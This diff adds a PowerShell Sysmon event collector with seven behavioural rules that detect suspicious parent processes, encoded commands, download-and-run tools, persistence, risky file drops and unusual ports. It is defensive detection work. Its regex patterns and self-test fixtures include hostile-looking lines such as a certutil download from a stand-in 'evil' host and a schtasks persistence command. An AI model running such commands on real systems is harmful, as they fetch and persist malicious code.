@@ -1,0 +1,408 @@
+﻿#Requires -Version 5.1
+<#
+.SYNOPSIS
+    Aegis-Immune 阶段二：Sysmon 事件驱动采集与行为规则引擎。
+
+.DESCRIPTION
+    从 Microsoft-Windows-Sysmon/Operational 读取事件，按行为规则做检测，
+    输出结构化告警（JSONL），并与 immune-tolerance.json 免疫耐受白名单联动以降噪。
+
+    设计目标（对应 PRR 阶段二验收项）：
+      - 从轮询（WMI）转向事件驱动（Event Log 订阅）
+      - 从文件名匹配转向行为链检测（父进程 / 命令行 / 网络 / 文件落点）
+      - 每条告警映射 MITRE ATT&CK 技术编号
+      - 命中前先过免疫耐受白名单，压制已知良好进程的噪声
+
+.PARAMETER Once
+    处理已有事件后退出（适合计划任务定时跑）。
+
+.PARAMETER Follow
+    持续订阅新事件（适合常驻）。
+
+.PARAMETER Minutes
+    Once 模式下回溯的时间窗口（分钟），默认 30。
+
+.PARAMETER MaxEvents
+    单次最多处理事件数，默认 2000。
+
+.PARAMETER OutFile
+    告警输出文件（JSONL），默认 C:\Logs\Sysmon-Alerts.jsonl。
+
+.PARAMETER SelfTest
+    用内置合成事件跑一遍规则，验证检测逻辑（无需安装 Sysmon）。
+
+.EXAMPLE
+    .\Sysmon-Collector.ps1 -SelfTest
+    .\Sysmon-Collector.ps1 -Once -Minutes 15
+    .\Sysmon-Collector.ps1 -Follow
+#>
+[CmdletBinding(DefaultParameterSetName = 'Once')]
+param(
+    [Parameter(ParameterSetName = 'Once')][switch]$Once,
+    [Parameter(ParameterSetName = 'Follow')][switch]$Follow,
+    [Parameter(ParameterSetName = 'Once')][int]$Minutes = 30,
+    [int]$MaxEvents = 2000,
+    [string]$OutFile = 'C:\Logs\Sysmon-Alerts.jsonl',
+    [switch]$SelfTest,
+    [switch]$Quiet
+)
+
+$ErrorActionPreference = 'Continue'
+$script:Channel = 'Microsoft-Windows-Sysmon/Operational'
+$script:OpsRoot = 'C:\Ops'
+$script:Stats = [ordered]@{ collected = 0; matched = 0; suppressed = 0; elapsedMs = 0 }
+
+# ---------------------------------------------------------------- 免疫耐受
+function Get-ImmuneTolerance {
+    <# 读取统一白名单；失败返回空表（不因白名单异常而中断检测）。 #>
+    $result = @{ paths = @(); cmdlinePatterns = @(); processNames = @() }
+    try {
+        $loader = Join-Path $script:OpsRoot 'computer\Load-Immunity.ps1'
+        if (Test-Path $loader) {
+            $data = & $loader -ErrorAction Stop
+            if ($data.categories) {
+                foreach ($c in $data.categories.PSObject.Properties) {
+                    $result.processNames += @($c.Value.processNames)
+                    $result.paths += @($c.Value.hardPaths)
+                    $result.paths += @($c.Value.pathPrefixes)
+                    $result.cmdlinePatterns += @($c.Value.cmdlinePatterns)
+                }
+            }
+            return $result
+        }
+        $json = Join-Path $script:OpsRoot 'computer\immune-tolerance.json'
+        if (Test-Path $json) {
+            $data = Get-Content -LiteralPath $json -Raw -Encoding UTF8 | ConvertFrom-Json
+            foreach ($c in $data.categories.PSObject.Properties) {
+                $result.processNames += @($c.Value.processNames)
+                $result.paths += @($c.Value.hardPaths)
+                $result.paths += @($c.Value.pathPrefixes)
+                $result.cmdlinePatterns += @($c.Value.cmdlinePatterns)
+            }
+        }
+    } catch {
+        Write-Verbose "读取免疫耐受失败：$($_.Exception.Message)"
+    }
+    $result.processNames = @($result.processNames | Where-Object { $_ } | Select-Object -Unique)
+    $result.paths = @($result.paths | Where-Object { $_ } | Select-Object -Unique)
+    $result.cmdlinePatterns = @($result.cmdlinePatterns | Where-Object { $_ } | Select-Object -Unique)
+    return $result
+}
+
+function Test-ImmuneSuppressed {
+    <# 判断事件是否落在免疫耐受范围内（已知良好，不告警）。 #>
+    param($Event, $Immune)
+    $img = [string]$Event.Image
+    $cmd = [string]$Event.CommandLine
+
+    if ($img) {
+        $leaf = [System.IO.Path]::GetFileNameWithoutExtension($img)
+        if ($Immune.processNames -contains $leaf) { return $true }
+        foreach ($p in $Immune.paths) {
+            if ($p -and $img.StartsWith($p, [System.StringComparison]::OrdinalIgnoreCase)) { return $true }
+        }
+    }
+    if ($cmd) {
+        foreach ($pat in $Immune.cmdlinePatterns) {
+            if ($pat -and $cmd -match $pat) { return $true }
+        }
+    }
+    return $false
+}
+
+# ---------------------------------------------------------------- 规则
+# 每条规则：id / level / technique / test(scriptblock) / detail(scriptblock)
+$script:Rules = @(
+    @{
+        id = 'R1'; level = 'high'; technique = 'T1059.001 / T1566'
+        name = '可疑父进程派生脚本解释器'
+        test = {
+            param($e)
+            $parent = ([string]$e.ParentImage).ToLower()
+            $child = ([string]$e.Image).ToLower()
+            $badParent = 'winword.exe', 'excel.exe', 'powerpnt.exe', 'outlook.exe', 'wscript.exe', 'cscript.exe', 'mshta.exe', 'acrord32.exe'
+            $badChild = 'powershell.exe', 'pwsh.exe', 'cmd.exe', 'mshta.exe', 'wscript.exe', 'cscript.exe', 'rundll32.exe', 'regsvr32.exe'
+            if (-not $parent) { return $false }
+            $p = $badParent | Where-Object { $parent.EndsWith($_) }
+            $c = $badChild | Where-Object { $child.EndsWith($_) }
+            return [bool]($p -and $c)
+        }
+        detail = { param($e) "父进程 $([System.IO.Path]::GetFileName($e.ParentImage)) 派生脚本宿主 $([System.IO.Path]::GetFileName($e.Image))" }
+    },
+    @{
+        id = 'R2'; level = 'high'; technique = 'T1059.001 / T1027'
+        name = '编码或混淆的命令行'
+        test = {
+            param($e)
+            $c = [string]$e.CommandLine
+            if (-not $c) { return $false }
+            return [bool]($c -match '(?i)(-enc(odedcommand)?\s|FromBase64String|IEX\s*\(|Invoke-Expression|-w\s+hidden|-windowstyle\s+hidden|::Load\()')
+        }
+        detail = { param($e) '命令行包含编码/隐藏窗口/动态执行特征' }
+    },
+    @{
+        id = 'R3'; level = 'high'; technique = 'T1105 / T1071'
+        name = '下载执行或外联工具'
+        test = {
+            param($e)
+            $c = [string]$e.CommandLine
+            if (-not $c) { return $false }
+            return [bool]($c -match '(?i)(DownloadString|DownloadFile|Net\.WebClient|certutil.*-urlcache|bitsadmin|Invoke-WebRequest.*-out|curl\s+http|wget\s+http)')
+        }
+        detail = { param($e) '命令行包含远程下载/落地特征' }
+    },
+    @{
+        id = 'R4'; level = 'medium'; technique = 'T1053.005 / T1547.001'
+        name = '持久化注册行为'
+        test = {
+            param($e)
+            $c = [string]$e.CommandLine
+            if (-not $c) { return $false }
+            return [bool]($c -match '(?i)(schtasks.*/create|Register-ScheduledTask|New-Service|sc\s+create|reg\s+add.*\\Run)')
+        }
+        detail = { param($e) '命令行包含计划任务/服务/启动项注册' }
+    },
+    @{
+        id = 'R5'; level = 'medium'; technique = 'T1547.001 / T1055'
+        name = '敏感目录落盘'
+        test = {
+            param($e)
+            $t = [string]$e.TargetFilename
+            if (-not $t) { return $false }
+            $ext = [System.IO.Path]::GetExtension($t).ToLower()
+            if ($ext -notin @('.exe', '.dll', '.ps1', '.bat', '.vbs', '.js', '.hta', '.scr')) { return $false }
+            return [bool]($t -match '(?i)(\\Startup\\|\\Tasks\\|\\Temp\\|\\Downloads\\|\\AppData\\Roaming\\)')
+        }
+        detail = { param($e) "可执行文件写入敏感目录：$($e.TargetFilename)" }
+    },
+    @{
+        id = 'R6'; level = 'medium'; technique = 'T1041 / T1571'
+        name = '非常规端口外联'
+        test = {
+            param($e)
+            $port = $e.DestinationPort
+            if (-not $port) { return $false }
+            $img = ([string]$e.Image).ToLower()
+            if ($img -match '(?i)(system|svchost|lsass|services\.exe)') { return $false }
+            return [bool]([int]$port -in 22, 23, 445, 3389, 4444, 5555, 6379, 9200, 11211)
+        }
+        detail = { param($e) "非系统进程连接 $($e.DestinationIp):$($e.DestinationPort)" }
+    },
+    @{
+        id = 'R7'; level = 'medium'; technique = 'T1055'
+        name = '从临时/下载目录加载模块'
+        test = {
+            param($e)
+            $img = [string]$e.ImageLoaded
+            if (-not $img) { return $false }
+            return [bool]($img -match '(?i)(\\Temp\\|\\Downloads\\|\\AppData\\Local\\Temp\\)' -and $img -match '\.dll$')
+        }
+        detail = { param($e) "DLL 从非常规路径加载：$($e.ImageLoaded)" }
+    }
+)
+
+function Invoke-RuleEngine {
+    <# 对一个标准化事件跑全部规则，返回命中列表。 #>
+    param($Event, $Immune)
+    $hits = @()
+    if ($Immune -and (Test-ImmuneSuppressed -Event $Event -Immune $Immune)) {
+        $script:Stats.suppressed++
+        return @()
+    }
+    foreach ($r in $script:Rules) {
+        $matched = $false
+        try { $matched = [bool](& $r.test $Event) } catch { $matched = $false }
+        if ($matched) {
+            $detail = ''
+            try { $detail = [string](& $r.detail $Event) } catch { }
+            $hits += [pscustomobject]@{
+                ts        = $Event.TimeCreated
+                rule      = $r.id
+                ruleName  = $r.name
+                level     = $r.level
+                technique = $r.technique
+                image     = $Event.Image
+                parent    = $Event.ParentImage
+                cmdline   = $Event.CommandLine
+                target    = $(if ($Event.TargetFilename) { $Event.TargetFilename } else { $Event.ImageLoaded })
+                dest      = $(if ($Event.DestinationIp) { "$($Event.DestinationIp):$($Event.DestinationPort)" } else { '' })
+                detail    = $detail
+                pid       = $Event.ProcessId
+                parentPid = $Event.ParentProcessId
+            }
+        }
+    }
+    return $hits
+}
+
+# ---------------------------------------------------------------- 事件标准化
+function ConvertFrom-SysmonEvent {
+    param([System.Diagnostics.Eventing.Reader.EventRecord]$Record)
+    $x = [xml]$Record.ToXml()
+    $h = @{}
+    foreach ($d in $x.Event.EventData.Data) { $h[[string]$d.Name] = [string]$d.'#text' }
+    return [pscustomobject]@{
+        TimeCreated     = $Record.TimeCreated
+        EventId         = $Record.Id
+        Image           = $h['Image']
+        CommandLine     = $h['CommandLine']
+        ParentImage     = $h['ParentImage']
+        ParentCommandLine = $h['ParentCommandLine']
+        User            = $h['User']
+        IntegrityLevel  = $h['IntegrityLevel']
+        ProcessId       = $h['ProcessId']
+        ParentProcessId = $h['ParentProcessId']
+        TargetFilename  = $h['TargetFilename']
+        TargetObject    = $h['TargetObject']
+        ImageLoaded     = $h['ImageLoaded']
+        DestinationIp   = $h['DestinationIp']
+        DestinationPort = $h['DestinationPort']
+        QueryName       = $h['QueryName']
+        Hashes          = $h['Hashes']
+    }
+}
+
+# ---------------------------------------------------------------- 输出
+function Write-Alert {
+    param($Alert)
+    $dir = Split-Path -Parent $OutFile
+    if ($dir -and -not (Test-Path $dir)) { New-Item -ItemType Directory -Path $dir -Force | Out-Null }
+    $json = $Alert | ConvertTo-Json -Compress -Depth 5
+    Add-Content -LiteralPath $OutFile -Value $json -Encoding UTF8
+    if (-not $Quiet) {
+        $color = switch ($Alert.level) { 'high' { 'Red' } 'medium' { 'Yellow' } default { 'Gray' } }
+        Write-Host ("[{0}] {1} {2} ({3}) — {4}" -f $Alert.level.ToUpper(), $Alert.rule, $Alert.ruleName, $Alert.technique, $Alert.detail) -ForegroundColor $color
+        if ($Alert.cmdline) { Write-Host ("        $($Alert.cmdline)") -ForegroundColor DarkGray }
+    }
+}
+
+# ---------------------------------------------------------------- 主流程
+function Invoke-Once {
+    $sw = [System.Diagnostics.Stopwatch]::StartNew()
+    $immune = Get-ImmuneTolerance
+    $since = (Get-Date).AddMinutes(-1 * $Minutes)
+
+    if (-not (Get-WinEvent -ListLog $script:Channel -ErrorAction SilentlyContinue)) {
+        Write-Warning "Sysmon 未安装或通道不存在：$($script:Channel)"
+        Write-Warning "安装步骤：winget install Microsoft.Sysmon  然后  sysmon64.exe -accepteula -i 部署配置"
+        return
+    }
+
+    $filter = @{
+        LogName   = $script:Channel
+        StartTime = $since
+        Id        = 1, 3, 11, 13, 22
+    }
+    try {
+        $records = Get-WinEvent -FilterHashtable $filter -MaxEvents $MaxEvents -ErrorAction Stop
+    } catch {
+        Write-Warning "读取事件失败：$($_.Exception.Message)"
+        return
+    }
+
+    foreach ($rec in $records) {
+        $script:Stats.collected++
+        $ev = ConvertFrom-SysmonEvent -Record $rec
+        # 只对进程创建/网络/模块加载做行为判定；文件与注册表事件用于 R5/R7
+        $hits = Invoke-RuleEngine -Event $ev -Immune $immune
+        foreach ($hit in $hits) { $script:Stats.matched++; Write-Alert -Alert $hit }
+    }
+    $sw.Stop()
+    $script:Stats.elapsedMs = $sw.ElapsedMilliseconds
+    Show-Stats
+}
+
+function Invoke-Follow {
+    <#
+      增量订阅：以 Event Log（事件源）为输入，按 RecordId 增量拉取。
+      注意：Register-ObjectEvent 的 -Action 运行在独立 runspace，无法调用本脚本函数，
+      因此这里用"事件日志增量拉取"替代 watcher（仍是事件驱动数据源，不再是 WMI 进程轮询）。
+    #>
+    param([int]$IntervalSeconds = 2)
+
+    $immune = Get-ImmuneTolerance
+    $lastRecordId = 0
+    try {
+        $lastRecordId = (Get-WinEvent -LogName $script:Channel -MaxEvents 1 -ErrorAction Stop).RecordId
+    } catch {
+        Write-Warning "Sysmon 未安装或通道不存在：$($script:Channel)"
+        return
+    }
+
+    Write-Host "事件驱动模式启动（增量订阅 $($script:Channel)，间隔 ${IntervalSeconds}s，Ctrl+C 退出）" -ForegroundColor Cyan
+    Write-Host "免疫耐受：进程名 $($immune.processNames.Count) / 路径 $($immune.paths.Count) / 命令行模式 $($immune.cmdlinePatterns.Count)" -ForegroundColor DarkGray
+
+    $poll = 0
+    try {
+        while ($true) {
+            $poll++
+            if ($poll % 30 -eq 0) { $immune = Get-ImmuneTolerance }   # 每 ~60s 刷新白名单
+            $recs = @()
+            try {
+                $recs = @(Get-WinEvent -FilterHashtable @{ LogName = $script:Channel; Id = 1, 3, 11, 13, 22 } -MaxEvents 200 -ErrorAction Stop |
+                        Where-Object { $_.RecordId -gt $lastRecordId } |
+                        Sort-Object RecordId)
+            } catch {
+                Start-Sleep -Seconds $IntervalSeconds
+                continue
+            }
+            foreach ($rec in $recs) {
+                $lastRecordId = [Math]::Max($lastRecordId, $rec.RecordId)
+                $script:Stats.collected++
+                $ev = ConvertFrom-SysmonEvent -Record $rec
+                foreach ($hit in (Invoke-RuleEngine -Event $ev -Immune $immune)) {
+                    $script:Stats.matched++
+                    Write-Alert -Alert $hit
+                }
+            }
+            Start-Sleep -Seconds $IntervalSeconds
+        }
+    } finally {
+        $script:Stats.elapsedMs = 0
+        Show-Stats
+        Write-Host "已停止订阅。" -ForegroundColor DarkGray
+    }
+}
+
+function Show-Stats {
+    Write-Host ("统计：采集 {0} 条事件 / 命中 {1} 条告警 / 白名单压制 {2} 条 / 耗时 {3} ms" -f `
+            $script:Stats.collected, $script:Stats.matched, $script:Stats.suppressed, $script:Stats.elapsedMs) -ForegroundColor Cyan
+}
+
+function Invoke-SelfTest {
+    <# 用合成事件验证规则逻辑，无需安装 Sysmon。 #>
+    $immune = [pscustomobject]@{
+        processNames = @('Code', 'devenv')
+        paths = @('C:\Program Files\Microsoft VS Code\')
+        cmdlinePatterns = @()
+    }
+    $cases = @(
+        @{ name = 'Word 派生 PowerShell（应命中 R1）'; expect = 'R1'; ev = [pscustomobject]@{ TimeCreated = Get-Date; ParentImage = 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE'; Image = 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'; CommandLine = 'powershell.exe' } },
+        @{ name = '编码命令行（应命中 R2）'; expect = 'R2'; ev = [pscustomobject]@{ TimeCreated = Get-Date; Image = 'C:\Windows\System32\cmd.exe'; CommandLine = 'powershell -enc SQBFAFgA' } },
+        @{ name = '下载执行（应命中 R3）'; expect = 'R3'; ev = [pscustomobject]@{ TimeCreated = Get-Date; Image = 'C:\Windows\System32\cmd.exe'; CommandLine = 'certutil -urlcache -split -f http://evil/x.exe x.exe' } },
+        @{ name = '持久化注册（应命中 R4）'; expect = 'R4'; ev = [pscustomobject]@{ TimeCreated = Get-Date; Image = 'C:\Windows\System32\schtasks.exe'; CommandLine = 'schtasks /create /tn evil /tr c:\x.exe /sc onlogon' } },
+        @{ name = 'Temp 落盘 exe（应命中 R5）'; expect = 'R5'; ev = [pscustomobject]@{ TimeCreated = Get-Date; TargetFilename = 'C:\Users\u\AppData\Local\Temp\a.exe' } },
+        @{ name = '非常规端口外联（应命中 R6）'; expect = 'R6'; ev = [pscustomobject]@{ TimeCreated = Get-Date; Image = 'C:\Users\u\a.exe'; DestinationIp = '1.2.3.4'; DestinationPort = '4444' } },
+        @{ name = '白名单压制（不应命中）'; expect = ''; ev = [pscustomobject]@{ TimeCreated = Get-Date; Image = 'C:\Program Files\Microsoft VS Code\Code.exe'; CommandLine = 'Code.exe --disable-gpu' } },
+        @{ name = '正常办公行为（不应命中）'; expect = ''; ev = [pscustomobject]@{ TimeCreated = Get-Date; Image = 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE'; ParentImage = 'C:\Windows\explorer.exe'; CommandLine = 'WINWORD.EXE /n' } }
+    )
+
+    $pass = 0; $fail = 0
+    foreach ($c in $cases) {
+        $hits = Invoke-RuleEngine -Event $c.ev -Immune $immune
+        $ids = @($hits | ForEach-Object { $_.rule })
+        $ok = if ($c.expect) { $ids -contains $c.expect } else { $ids.Count -eq 0 }
+        if ($ok) { $pass++; Write-Host ("  PASS  {0}" -f $c.name) -ForegroundColor Green }
+        else { $fail++; Write-Host ("  FAIL  {0}  期望={1} 实际={2}" -f $c.name, $c.expect, ($ids -join ',')) -ForegroundColor Red }
+    }
+    Write-Host ("自测结果：$pass 通过 / $fail 失败（共 $($cases.Count) 项）") -ForegroundColor $(if ($fail -eq 0) { 'Green' } else { 'Red' })
+    return ($fail -eq 0)
+}
+
+# ---------------------------------------------------------------- 入口
+if ($SelfTest) {
+    $ok = Invoke-SelfTest
+    exit $(if ($ok) { 0 } else { 1 })
+}
+elseif ($Follow) { Invoke-Follow }
+else { Invoke-Once }
